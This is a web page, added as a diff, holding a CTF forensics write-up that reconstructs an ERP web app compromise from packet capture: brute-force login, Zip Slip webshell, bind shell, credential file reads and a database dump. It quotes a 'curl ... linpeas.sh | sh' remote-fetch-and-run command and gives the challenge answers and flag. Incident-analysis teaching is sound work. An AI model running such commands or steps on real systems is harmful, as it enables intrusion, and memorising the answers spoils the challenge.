@@ -1,0 +1,146 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Incident 1 | Writeup · Gregorius Ramothy</title>
+<meta name="description" content="Forensics writeup from ACE CTF 2026.">
+<meta name="theme-color" content="#14213d">
+<meta name="color-scheme" content="dark">
+<meta name="robots" content="noindex, nofollow">
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/css/style.css">
+<script>document.documentElement.classList.add("js");</script>
+<script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+
+<a class="skip-link" href="#content">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+
+<nav class="site-nav" aria-label="Primary">
+  <div class="wrap nav-inner">
+    <button class="menu-btn" id="menu-toggle" aria-label="Menu" aria-expanded="false" aria-controls="nav-links">
+      <span></span><span></span>
+    </button>
+    <div class="links" id="nav-links">
+      <a href="../index.html#experience">Experience</a>
+      <a href="../index.html#achievements">Achievements</a>
+      <a href="../index.html#writeups" aria-current="true">Writeups</a>
+      <a href="../index.html#skills">Skills</a>
+      <a href="../index.html#contact">Contact</a>
+    </div>
+  </div>
+</nav>
+
+<main id="content">
+<article class="wu-page wrap">
+  <p class="wu-back"><a href="../index.html#writeups">← All writeups</a></p>
+  <header class="wu-page-head">
+    <p class="label">ACE CTF · 2026</p>
+    <h1>Incident 1</h1>
+    <div class="wu-meta">
+      <span class="wu-cat">Forensics</span>
+    </div>
+  </header>
+  <div class="wu-body">
+<p><img src="assets/ace-4df11bffae.webp" alt="Screenshot 1 from the Incident 1 writeup" width="606" height="672" loading="lazy" decoding="async"></p>
+<h3>Executive Summary</h3>
+<p>The challenge gives <code>artifact.pcapng</code>, a capture of the full attack on the ERP web app of PT. Nusantara Kargo. The goal is to rebuild the incident from the network traffic and answer the forensic questions.</p>
+<p>The attacker did content discovery, brute-forced the login, and used a Zip Slip bug in the backup restore feature to upload a webshell. With the webshell they got a bind shell, escalated privileges, got database credentials, and extracted data from the server. I rebuilt each step with <code>tshark</code>, using packet analysis and TCP streams.</p>
+<h3>Technical Report</h3>
+<p><strong>Question 1:</strong> Determine the IP addresses of the attacker and the victim (format: <code>ip_attacker:ip_victim</code>).</p>
+<p><img src="assets/ace-5b52e43e91.webp" alt="Screenshot 2 from the Incident 1 writeup" width="1200" height="109" loading="lazy" decoding="async"></p>
+<p>The conversation has only 2 IPs. <code>103.150.227.66</code> sent 166 kB and <code>10.0.2.15</code> received 166 kB. So <code>10.0.2.15</code> is the attacker and <code>103.150.227.66</code> is the victim.</p>
+<p><strong>Answer:</strong> <code>10.0.2.15:103.150.227.66</code></p>
+<p><strong>Question 2:</strong> After the enumeration phase, which port did the attacker focus the attack on? (format: number)</p>
+<p><img src="assets/ace-f3ca585ac6.webp" alt="Screenshot 3 from the Incident 1 writeup" width="1200" height="367" loading="lazy" decoding="async"></p>
+<p><img src="assets/ace-055a5603a6.webp" alt="Screenshot 4 from the Incident 1 writeup" width="1200" height="325" loading="lazy" decoding="async"></p>
+<p>I filtered GET and POST requests. All packets go to port 8080.</p>
+<p><strong>Answer:</strong> <code>8080</code></p>
+<p><strong>Question 3:</strong> On that port, the attacker performed content discovery. Which tool was used? (format: <code>toolname vX.X.X</code>)</p>
+<p><img src="assets/ace-05b74687f8.webp" alt="Screenshot 5 from the Incident 1 writeup" width="467" height="156" loading="lazy" decoding="async"></p>
+<p>I looked at the User-Agent in all GET requests: <code>Fuzz Faster U Fool v2.1.0</code>.</p>
+<p><strong>Answer:</strong> <code>ffuf v2.1.0</code></p>
+<p><strong>Question 4:</strong> Which valid path found during content discovery did the attacker use as the entry point for the next stage? (format: <code>/path</code>)</p>
+<p><img src="assets/ace-0b4c10767b.webp" alt="Screenshot 6 from the Incident 1 writeup" width="1200" height="557" loading="lazy" decoding="async"></p>
+<p>After ffuf found the backend endpoint, the attacker tested it with <code>curl</code>, and it was active.</p>
+<p><strong>Answer:</strong> <code>/backend</code></p>
+<p><strong>Question 5:</strong> Through that entry point, the attacker targeted the login endpoint. How many failed password attempts were sent before the successful login? (format: number)</p>
+<p><img src="assets/ace-a0924e06ba.webp" alt="Screenshot 7 from the Incident 1 writeup" width="1200" height="577" loading="lazy" decoding="async"></p>
+<p>Filtering with <code>http.request.method=="POST" &amp;&amp; http.request.uri=="/backend/login"</code> gives 1280 login requests in total. Then I filtered for the request that succeeded and was sent to <code>/backend</code>.</p>
+<p><img src="assets/ace-f590d21a31.webp" alt="Screenshot 8 from the Incident 1 writeup" width="1175" height="115" loading="lazy" decoding="async"></p>
+<p>So only 1279 failed.</p>
+<p><strong>Answer:</strong> <code>1279</code></p>
+<p><strong>Question 6:</strong> Which credential did the attacker successfully use to log in? (format: <code>username:password</code>)</p>
+<p><img src="assets/ace-29ec783148.webp" alt="Screenshot 9 from the Incident 1 writeup" width="1200" height="576" loading="lazy" decoding="async"></p>
+<p>The successful packet is number 33180. Tracing back a bit, the login request is in packet 33177. Its username is <code>budi.santoso</code> and its password is <code>poohbear1</code>.</p>
+<p><strong>Answer:</strong> <code>budi.santoso:poohbear1</code></p>
+<p><strong>Question 7:</strong> After gaining access, the attacker uploaded a file to abuse an existing feature. What is the name of that file? (format: filename with extension, e.g. <code>file.ext</code>)</p>
+<p><img src="assets/ace-489a0de5b7.webp" alt="Screenshot 10 from the Incident 1 writeup" width="1200" height="561" loading="lazy" decoding="async"></p>
+<p>After getting access, the attacker uploaded <code>evil.zip</code> to <code>backend/backup/restore</code>. It contains a malicious file: <code>shell.php</code>.</p>
+<p><strong>Answer:</strong> <code>evil.zip</code></p>
+<p><strong>Question 8:</strong> That upload led to code execution. What type of shell did the attacker use to get interactive access? (format: lowercase, space-separated)</p>
+<p><img src="assets/ace-3de57d05e3.webp" alt="Screenshot 11 from the Incident 1 writeup" width="1200" height="561" loading="lazy" decoding="async"></p>
+<p>The server binds and listens on port 4444, then calls <code>s.accept()</code>. So the server opens the port and waits for the attacker to connect.</p>
+<p><strong>Answer:</strong> <code>bind shell</code></p>
+<p><strong>Question 9:</strong> Which port was used for that shell session? (format: number)</p>
+<p><strong>Answer:</strong> <code>4444</code></p>
+<p><strong>Question 10:</strong> Through that session, the attacker started enumerating the host. What was the 5th command executed after getting the shell? (format: lowercase)</p>
+<p>I filtered with <code>tcp.port==4444</code> and followed the TCP stream of packet 33231.</p>
+<p><img src="assets/ace-4b9b0c8add.webp" alt="Screenshot 12 from the Incident 1 writeup" width="1200" height="607" loading="lazy" decoding="async"></p>
+<p>The 5th command was <code>cat .env</code>.</p>
+<p><strong>Answer:</strong> <code>cat .env</code></p>
+<p><strong>Question 11:</strong> Right after reading <code>.env</code>, the attacker tried to open another credential file but failed. What is the name of that file? (format: filename with extension)</p>
+<p><img src="assets/ace-fad19da322.webp" alt="Screenshot 13 from the Incident 1 writeup" width="796" height="246" loading="lazy" decoding="async"></p>
+<p>Still in the same stream, a bit further after <code>cat .env</code>, the attacker tried <code>cat /root/db_backup.conf</code>, but it failed.</p>
+<p><strong>Answer:</strong> <code>db_backup.conf</code></p>
+<p><strong>Question 12:</strong> The attacker could not read that file as the current user, so they prepared to escalate privileges. What is the full command used to download and immediately run a script? (copy it exactly as seen in the traffic)</p>
+<p><img src="assets/ace-0fdb5884dc.webp" alt="Screenshot 14 from the Incident 1 writeup" width="990" height="735" loading="lazy" decoding="async"></p>
+<p>After the failed read of <code>db_backup.conf</code>, the attacker tried privilege escalation with this command:</p>
+<pre><code>curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+</code></pre>
+<p><strong>Answer:</strong> <code>curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh</code></p>
+<p><strong>Question 13:</strong> After that privilege-escalation enumeration, the attacker exploited a kernel vulnerability to become root. Which CVEs were chained in the exploit?</p>
+<p><img src="assets/ace-e61b114b14.webp" alt="Screenshot 15 from the Incident 1 writeup" width="773" height="815" loading="lazy" decoding="async"></p>
+<p>After running PEASS-ng, the attacker ran a script from <code>https://github.com/v4bel/dirtyfrag</code>. I opened that repo and found the CVE exploit:</p>
+<p><img src="assets/ace-088b87927f.webp" alt="Screenshot 16 from the Incident 1 writeup" width="1200" height="588" loading="lazy" decoding="async"></p>
+<p><strong>Answer:</strong> <code>CVE-2026-43284:CVE-2026-43500</code></p>
+<p><strong>Question 14:</strong> Now running as root, the attacker finally read the credential file that had been blocked and used it to export the database. What password was used?</p>
+<p><img src="assets/ace-d2d47e3529.webp" alt="Screenshot 17 from the Incident 1 writeup" width="922" height="803" loading="lazy" decoding="async"></p>
+<p>After getting root, the attacker opened <code>db_backup.conf</code> again and got the password.</p>
+<p><strong>Answer:</strong> <code>B@ckupM4ster!2026</code></p>
+<p><strong>Question 15:</strong> The attacker then pulled the exported database off the server. At what time (in UTC) was the dump file downloaded? (format: <code>YYYY-MM-DD HH:MM:SS</code>)</p>
+<p><img src="assets/ace-ded2f787bc.webp" alt="Screenshot 18 from the Incident 1 writeup" width="772" height="387" loading="lazy" decoding="async"></p>
+<p>The attacker dumped the database and saved it as <code>erp_download.sql</code> in packet 33744.</p>
+<p><img src="assets/ace-f9b290f1b6.webp" alt="Screenshot 19 from the Incident 1 writeup" width="1200" height="280" loading="lazy" decoding="async"></p>
+<p>The attacker downloaded the <code>.sql</code> file at <code>2026-05-28 04:34:25</code>.</p>
+<p><strong>Answer:</strong> <code>2026-05-28 04:34:25</code></p>
+<p><strong>Question 16:</strong> With the database exported, the attacker now has the personal data of the company's customers and employees. How many customer and employee records were exposed in total?</p>
+<p><img src="assets/ace-6d0a974693.webp" alt="Screenshot 20 from the Incident 1 writeup" width="1200" height="264" loading="lazy" decoding="async"></p>
+<p><img src="assets/ace-8337d93dbf.webp" alt="Screenshot 21 from the Incident 1 writeup" width="1200" height="249" loading="lazy" decoding="async"></p>
+<p>There are 10 employees and 10 customers, so the total is 20.</p>
+<p><strong>Answer:</strong> <code>20</code></p>
+<p><img src="assets/ace-8a40440a99.webp" alt="Screenshot 22 from the Incident 1 writeup" width="1200" height="1489" loading="lazy" decoding="async"></p>
+<h3>Conclusion</h3>
+<p>This challenge shows that network traffic analysis can rebuild the whole kill chain without touching the target system. Using <code>tshark</code> to analyze packets, HTTP requests, and TCP streams, every stage was found: content discovery, login brute force, Zip Slip exploitation, bind shell, privilege escalation, and database exfiltration. This gives a good view of how to investigate an incident with network evidence, and why it matters to rebuild the attacker's actions step by step to find the techniques, the vulnerabilities, and the impact.</p>
+<p><strong>Flag:</strong> <code>ACE{7c1f9e4a2b8d6f0c3e5a1d9b4f6e2c8a7d1f0b3e}</code></p>
+  </div>
+  <nav class="wu-pager" aria-label="Writeups">
+    <a class="wu-pager-link wu-prev" href="bits-ctf-2026-wifies-lover-3.html"><span>← Previous</span>Wifies_Lover #3</a>
+    <a class="wu-pager-link wu-next" href="ace-ctf-2026-seorang-ceo.html"><span>Next →</span>seorang CEO</a>
+  </nav>
+  <p class="wu-source">Source: <a href="https://github.com/rem0vegg/writeups/blob/main/2026/ACECTF2026/forensics/Incident%201.md" target="_blank" rel="noopener noreferrer">view the markdown on GitHub ↗</a></p>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <span>© <span id="year">2026</span> Gregorius Ramothy Lumban Raja</span>
+    <span>Jakarta, Indonesia</span>
+    <a href="../index.html#top">Top ↑</a>
+  </div>
+</footer>
+
+</body>
+</html>
